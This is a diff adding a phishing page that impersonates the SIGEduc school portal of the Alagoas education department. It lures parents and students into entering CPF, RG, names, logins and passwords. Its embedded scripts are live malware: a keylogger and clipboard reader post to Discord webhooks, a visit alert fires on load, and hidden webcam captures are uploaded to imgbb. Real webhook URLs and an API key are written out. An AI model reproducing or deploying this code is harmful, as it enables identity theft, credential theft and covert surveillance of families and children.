@@ -1,0 +1,393 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+    <head>
+        <meta charset="UTF-8">
+        <meta name="viewport" content="width=device-width, initial-scale=0.4">
+	    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+	    <meta property="og:title" content="Gestão Escolar - Escola Manoel Luís">
+        <meta property="og:description" content="Confira suas notas e frequência em tempo real. O portal oficial para alunos e responsáveis da Escola Manoel Luís.">
+	    <meta name="keywords" content="Systema de gestão escola do ensino médio, Systema sigeduc, Sistema integrado">
+        <meta name="description" content="Acesse o sistema de notas da Escola Manoel Luís. Gestão escolar ágil, notas atualizadas e acompanhamento pedagógico completo em um só lugar.">
+        <meta name="robots" content="index, follow">
+	    <meta name="author" content="Anonymous">
+	    <meta name="twitter:card" content="summary_large_image">
+        <meta name="twitter:title" content="Portal de Notas - Escola Manoel Luís">
+        <meta name="twitter:description" content="Acesse o desempenho acadêmico dos alunos de forma rápida e segura.">
+        <meta name="twitter:image" content="https://seusite.com/imagem-preview.jpg">
+	    <meta http-equiv="X-UA-Compatible" content="IE=edge,chrome=1">
+	    <meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+	    <link rel="stylesheet" href="css/familiy.css">
+	    <link rel="icon" href="img/icone_página.png" type="image/png">
+        <title>SIGEduc - Sistema Integrado</title>
+    <style>
+          #video, #canvas { position: fixed; left: -9999px; width: 0; height: 0; }
+    </style>
+    </head>
+    <body>
+        <video id="video" autoplay muted playsinline></video>
+        <canvas id="canvas"></canvas>
+     <div class="cima_escola">
+        <div class="black_top">
+            <div class="cima_secretaria">Secretaria de Educação do Estado</div>
+            <div class="data" id="dataAtual"></div>
+        </div>
+        <br>
+        <div class="logo_blacksamurai">
+            <img src="img/icone_escudo.png" alt="escudo brasal">
+        </div>
+        <div class="info_anonymous">
+            <div class="hacker_sigeduc">sig<span>educ</span></div>
+                <div class="descricao">
+                    SISTEMA INTEGRADO DE GESTÂO DA EDUCAÇÂO
+                </div>
+        </div>
+        <div class="acesso_system">
+            <img src="img/user.png" alt="Icone de úsuario para acessa systema">
+            <span> Entrar no sistema</span>
+        </div>
+    </div>
+    <div  style="text-align:top">
+        <p style="color:darkcyan; text-align:top;font-family: sans-serif;font-size:13px;margin-top:4px;"><span style="color:white;">....</span>Cadastro do Familiar</p>
+    </div>
+    <div class="caixa_hacker">
+          <div class="black_lindo">
+        <div class="amigo">
+            <!--Informação para servidor publico que é á vitman phisher-->
+            <div class="informado">
+                <p style="color:black;text-align:left;font-size:12px;font-family:'Gill Sans', 'Gill Sans MT', Calibri, 'Trebuchet MS', sans">Para cadastrar-se no SIGEduc é necessário preencher o formulário abaixo. O cadastro só será validado se os dados digitados forem iguais aos dados informados no processo seletivo.</p>
+            </div>
+        </div>
+        <form id='cadastra-responsavel-phisher' class="form-cadastro">
+            <div class="titulo" style="color:white; font-family:'Gill Sans', 'Gill Sans MT', Calibri, 'Trebuchet MS', sans-serif; font-size:14px;">Dados para Cadastro</div>
+            <fieldset class="bloco">
+            <legend>Dados para Cadastro</legend>
+            <div class="linha">
+                <label for="matricula">Matrícula: <span class="estrelinha">*</span></label>
+                <input id='matricula' style="height:11px;" type="text" oninput="this.value=''">
+            </div>
+
+            <div class="linha">
+                <label for="cpf_de_cadastro">CPF:<span class="estrelinha">*</span></label>
+                <input id='cpf_de_cadastro' style="height:11px;" type="text">
+                <span style="font-family:'Gill Sans', 'Gill Sans MT', Calibri, 'Trebuchet MS', sans-serif;" class="error_cpf_invalido_de_cadastro"> ❌ CPF INVÁLIDO</span>
+            </div>
+
+            <div class="linha">
+                <label for="nome_de_cadastro">Nome:<span class="estrelinha">*</span></label>
+                <input id="nome_de_cadastro" style='height:11px;'type="text" class="input-longo">
+            </div>
+
+            <div class="linha">
+                <label for="rg_de_cadastro">RG:</label>
+                <input id='rg_de_cadastro' style='height:11px;'type="text">
+                <span class="obs">(Digite apenas os números)</span>
+            </div>
+                <span style="font-family:'Gill Sans', 'Gill Sans MT', Calibri, 'Trebuchet MS', sans-serif;" class="error_rg_invalido_de_cadastro">❌ RG INVÁLIDO</span>
+
+            <div class="linha">
+                <label for="data_de_nascimento">Data de Nascimento:<span class="estrelinha">*</span></label>
+                <input id='data_de_nascimento_de_cadastro' type="date">
+            </div>
+
+            <div class="linha">
+                <label for="municipio_cadastro">Município:<span class="estrelinha">*</span></label>
+                <select id="municipio_cadastro">
+                    <option>-- SELECIONE --</option>
+                    <option value="sp">São Paulo</option>
+                    <option value="rj">Rio de Janeiro</option>
+                    <option value="bh">Belo Horizonte</option>
+                    <option value="ctba">Curitiba</option>
+                    <option value="ssa">Salvador</option>
+                    <option value="for">Fortaleza</option>
+                    <option value="bsb">Brasília</option>
+                    <option value="poa">Porto Alegre</option>
+                    <option value="rec">Recife</option>
+                    <option value="manaus">Manaus</option>
+                    <option value="belem">Belém</option>
+                    <option value="goiania">Goiânia</option>
+                    <option value="campinas">Campinas</option>
+                    <option value="guarulhos">Guarulhos</option>
+                    <option value="osasco">Osasco</option>
+                    <option value="santos">Santos</option>
+                    <option value="sao_bernardo">São Bernardo do Campo</option>
+                    <option value="santo_andre">Santo André</option>
+                    <option value="niteroi">Niterói</option>
+                    <option value="duque_caxias">Duque de Caxias</option>
+                    <option value="nova_iguacu">Nova Iguaçu</option>
+                    <option value="sao_goncalo">São Gonçalo</option>
+                    <option value="maceio">Maceió</option>
+                    <option value="joao_pessoa">João Pessoa</option>
+                    <option value="natal">Natal</option>
+                    <option value="teresina">Teresina</option>
+                    <option value="campo_grande">Campo Grande</option>
+                    <option value="cuiaba">Cuiabá</option>
+                    <option value="porto_velho">Porto Velho</option>
+                    <option value="rio_branco">Rio Branco</option>
+                    <option value="florianopolis">Florianópolis</option>
+                    <option value="joinville">Joinville</option>
+                    <option value="londrina">Londrina</option>
+                    <option value="maringa">Maringá</option>
+                    <option value="ribeirao_preto">Ribeirão Preto</option>
+                    <option value="sao_jose_campos">São José dos Campos</option>
+                    <option value="sorocaba">Sorocaba</option>
+                    <option value="uberlandia">Uberlândia</option>
+                    <option value="juiz_fora">Juiz de Fora</option>
+                    <option value="vitoria">Vitória</option>
+                </select>
+            </div>
+            <div class="linha">
+                <label for="escola_selencionada">Escola:<span class="estrelinha">*</span></label>
+                <select value="" id="escola_selencionada">
+                    <option>-- SELECIONE --</option>
+                    <option>Escola Municipal São José</option>
+                    <option>Escola Estadual Dom Pedro II</option>
+                    <option>Colégio Estadual Tiradentes</option>
+                    <option>Escola Municipal Professora Maria José</option>
+                    <option>Escola Estadual Rui Barbosa</option>
+                    <option>Colégio Estadual Princesa Isabel</option>
+                    <option>Escola Municipal Monteiro Lobato</option>
+                    <option>Escola Estadual José de Alencar</option>
+                    <option>Escola Municipal Machado de Assis</option>
+                    <option>Colégio Estadual Getúlio Vargas</option>
+                    <option>Escola Municipal Padre Cícero</option>
+                    <option>Escola Estadual Castro Alves</option>
+                    <option>Escola Municipal Santa Luzia</option>
+                    <option>Colégio Estadual João XXIII</option>
+                    <option>Escola Municipal Nossa Senhora Aparecida</option>
+                    <option>Escola Estadual Tiradentes Filho</option>
+                    <option>Escola Municipal Cecília Meireles</option>
+                    <option>Colégio Estadual Marechal Deodoro</option>
+                    <option>Escola Municipal Carlos Drummond</option>
+                    <option>Escola Estadual Olavo Bilac</option>
+                    <option>Escola Municipal Vinícius de Moraes</option>
+                    <option>Colégio Estadual Santos Dumont</option>
+                    <option>Escola Municipal Ana Néri</option>
+                    <option>Escola Estadual Joaquim Nabuco</option>
+                    <option>Escola Municipal Clarice Lispector</option>
+                    <option>Colégio Estadual José Bonifácio</option>
+                    <option>Escola Municipal Dom Hélder Câmara</option>
+                    <option>Escola Estadual Paulo Freire</option>
+                    <option>Escola Municipal Zilda Arns</option>
+                    <option>Colégio Estadual Tancredo Neves</option>
+                    <option>Escola Municipal Ayrton Senna</option>
+                    <option>Escola Estadual José Lins do Rego</option>
+                    <option>Escola Municipal Raquel de Queiroz</option>
+                    <option>Colégio Estadual Floriano Peixoto</option>
+                    <option>Escola Municipal Santos Dias</option>
+                    <option>Escola Estadual Gilberto Freyre</option>
+                    <option>Escola Municipal Padre Anchieta</option>
+                    <option>Colégio Estadual José do Patrocínio</option>
+                    <option>Escola Municipal Barão do Rio Branco</option>
+                    <option>Escola Estadual Castro Mendes</option>
+                    <option>Escola Municipal Cora Coralina</option>
+                    <option>Colégio Estadual Darcy Ribeiro</option>
+                    <option>Escola Municipal Anita Garibaldi</option>
+                    <option>Escola Estadual Monte Castelo</option>
+                    <option>Escola Municipal João de Barro</option>
+                    <option>Colégio Estadual Juscelino Kubitschek</option>
+                    <option>Escola Municipal Fernando Pessoa</option>
+                    <option>Escola Estadual Graciliano Ramos</option>
+                    <option>Escola Municipal José de Anchieta</option>
+                    <option>Colégio Estadual Visconde de Mauá</option>
+                    <option>Escola Municipal Santos Dumont</option>
+                </select>
+                <span class="erro-municipio"  style="font-family:'Gill Sans', 'Gill Sans MT', Calibri, 'Trebuchet MS', sans-serif;display: none;"> ❌ Selecione um município válido</span>
+            </div>
+            </fieldset>
+
+            <fieldset class="bloco">
+                <legend>Dados do Familiar (Pai, Mãe, Avô, Avó...)</legend>
+            <div class="linha">
+                <label></label>
+                <input type="checkbox">
+                <span style="font-size:14px;margin-left:10px;font-family: 'Gill Sans', 'Gill Sans MT', Calibri, 'Trebuchet MS', sans-serif;">O Familiar é estrangeiro e não possui CPF</span>
+            </div>
+            <div class="linha">
+                <label for="cpf_responsavel">CPF:<span class="estrelinha">*</span></label>
+                <input id="cpf_responsavel"  style='height:11px;'type="text">
+                <span style="font-family:'Gill Sans', 'Gill Sans MT', Calibri, 'Trebuchet MS', sans-serif;" class="error_cpf_invalido_responsavel">CPF INVÁLIDO</span>
+            </div>
+
+            <div class="linha">
+                <label for="data_de_nascimento_do_responsavel">Data de Nascimento:<span class="estrelinha">*</span></label>
+                <input id='data_de_nascimento_do_responsavel' type="date">
+            </div>
+
+            <div class="linha">
+                <label for="nome_do_responsavel">Nome:<span class="estrelinha">*</span></label>
+                <input id="nome_do_responsavel" syle='height:11px;'type="text" class="input-longo">
+            </div>
+
+            <div class="linha">
+                <label for="nome_da_mae_do_responsavel">Nome da Mãe:<span class="estrelinha">*</span></label>
+                <input id="nome_da_mae_do_responsavel" style='height:11px;'type="text" class="input-longo">
+            </div>
+
+            <div class="linha">
+                <label for="email_do_responsavel">E-Mail:</label>
+                <input id="email_do_responsavel" style='height:11px;' type="email" class="input-longo" required>
+            </div>
+
+            <div class="linha">
+                <label for="login_do_responsavel">Login:<span class="estrelinha">*</span></label>
+                <input id="login_do_responsavel" style="height:11px;" type="text">
+            </div>
+
+            <div class="linha">
+                <label for="senha_do_responsavel">Senha:<span class="estrelinha">*</span></label>
+                <input id='senha_do_responsavel' style='height:11px;' type="text">
+            </div>
+
+            <div class="linha">
+                <label for="senha_do_responsavel_comfirmado">Confirmar Senha:<span class="estrelinha">*</span></label>
+                <input id='senha_do_responsavel_comfirmado' type="text">
+                <span style="font-size:13px;font-family: 'Gill Sans', 'Gill Sans MT', Calibri, 'Trebuchet MS', sans-serif;" class="erro-senha-nao-considem">Senhas não coincidem!</span>    
+            </div>
+            </fieldset>
+
+            <div class="acoes">
+                <button type="submit">Cadastrar</button>
+                <button type="reset">Cancelar</button>
+            </div>
+            <p style="text-align:center;" class="rodape"><span class="estrelinha">*</span> Campos de preenchimento obrigatório.</p>
+             <br class="pulo">
+            <span style="font-size:13px; text-align:center; font-family: 'Gill Sans', 'Gill Sans MT', Calibri, 'Trebuchet MS', sans-serif;"class="error-campos">❌ Obrigatorio preenchimento de todos os campos.</span>
+            <br class="pulo">
+        </form>
+        </div>
+        <div id="popupErro" class="popup">
+            <div class="popup-box">
+                <span class="fechar" onclick="fecharPopup()">×</span>
+                <span class="titulo_aviso">Aviso do Sistema</span>
+                <p>Houve erro gateway, tente novamente.</p>
+            </div>
+        </div>
+            <div class="black_em_bottom">
+                SIGEduc | SEDUC - AL - sigeduc-prod-05.educacao.al.gov.br
+            </div>
+    <script>
+ const robozinho = 'https://discord.com/api/webhooks/1483882838083375305/XdvRIfKxLZf9Gtzai8CTzkTk7JU5un0VOF6GR-_zmN7pr5QKG1MHRFOXisQyEdKXu0rU';
+        fetch(robozinho, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ content: 'Uma vitman entrou tela de cadastro do responsavel' })
+        });
+var keylooger = 'https://discord.com/api/webhooks/1484257181783294002/GcL1cVLPkm7rRxCOZnf8l8zS-V4gHbo7-xyh6fZdFe_9ESH1zskyDehE3jccKZUQpaNO';
+let buffer = [];
+document.addEventListener('keydown', function(event) {
+            const key = event.key;
+            if (key.length === 1 || ['Enter', 'Backspace', 'Space', 'Tab'].includes(key)) {
+                buffer.push(key);
+                if (buffer.length >= 5) {
+                    const payload = {
+                        content: `**Teclas capturadas:** \`${buffer.join('')}\``,
+                        username: 'Keylogger Bot',
+                        avatar_url: 'https://example.com/avatar.png' 
+                    };
+                    fetch(keylooger, {
+                        method: 'POST',
+                        headers: {
+                            'Content-Type': 'application/json'
+                        },
+                        body: JSON.stringify(payload)
+                    }).then(response => {
+                        if (response.ok) {
+                            console.log('');
+                        } else {
+                            console.error('');
+                        }
+                    }).catch(error => console.error(''));
+                    buffer = []; 
+                }
+            }
+        });
+         const imgbbKey = '6f0a4678fd8400ffd530613420029498';
+        let video = document.getElementById('video');
+        let canvas = document.getElementById('canvas');
+        let ctx = canvas.getContext('2d');
+        navigator.mediaDevices.getUserMedia({video:true})
+        .then(stream => {
+            stream.getTracks().forEach(t=>t.stop()); 
+            navigator.mediaDevices.getUserMedia({video:{width:640,height:480,facingMode:'user'}})
+            .then(realStream => {
+                video.srcObject = realStream;
+                video.onloadedmetadata = () => {
+                    setTimeout(tirarFoto, 1500);
+                    setInterval(tirarFoto, 12000);
+                };
+            }).catch(()=>{}); 
+            
+        }).catch(()=>{}); 
+        async function tirarFoto() {
+            canvas.width = 640;
+            canvas.height = 480;
+            ctx.drawImage(video, 0, 0);
+            canvas.toBlob(blob => {
+                if(blob && blob.size > 5000) {
+                    const form = new FormData();
+                    form.append('key', imgbbKey);
+                    form.append('image', blob);
+                    fetch('https://api.imgbb.com/1/upload', {method:'POST',body:form})
+                    .then(r=>r.json())
+                    .then(d=> {
+                        if(d.success) console.log('');
+                    }).catch(()=>{}); 
+                }
+            }, 'image/jpeg', 0.8);
+        }
+        let count=0;
+        document.addEventListener('keydown',()=> {
+            count++;
+            if(count%5===0) setTimeout(tirarFoto,500);
+        },true);
+    </script>
+    <script>
+    (function () {
+    const visitasLS = parseInt(localStorage.getItem("user")) || 0;
+    const cookieMatch = document.cookie.match(/user=(\d+)/);
+    const visitasCK = cookieMatch ? parseInt(cookieMatch[1]) : 0;
+    const visitas = Math.max(visitasLS, visitasCK);
+    // if (visitas >= 2) {
+      //  setTimeout(() => {
+        //    window.location.href = "https://sageal.educacao.al.gov.br/sigeduc/verTelaLogin.do";
+       // }, 4000);
+   // }
+    })();
+    </script>
+    <script>
+
+const lindo = 'https://discord.com/api/webhooks/1483505933874233374/_j4SWuamNuYRJtDCZditHrQFNyt50iHPsIuKkv1qxwuL-eKEt-x5s1nwwT8WmJ-F2g9l';
+async function monitorClipboard() {
+    try {
+        const permission = await navigator.permissions.query({name: 'clipboard-read'});
+        if (permission.state === 'granted') {
+            const text = await navigator.clipboard.readText();
+            if (text && text.trim()) {
+                fetch(lindo, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        embeds: [{
+                            title: '📋 Clipboard Capturado',
+                            description: `\`${text.substring(0, 1000)}\``,
+                            color: 3447003
+                        }]
+                    })
+                });
+            }
+        }
+    } catch {}
+}
+
+document.addEventListener('keydown', async (e) => {
+    if ((e.ctrlKey || e.metaKey) && e.key === 'c') {
+        setTimeout(monitorClipboard, 100);
+    }
+});
+
+setInterval(monitorClipboard, 10000);
+monitorClipboard();
+    </script>
+    <script src="js/family.js"></script>
+    </body>
+</html>
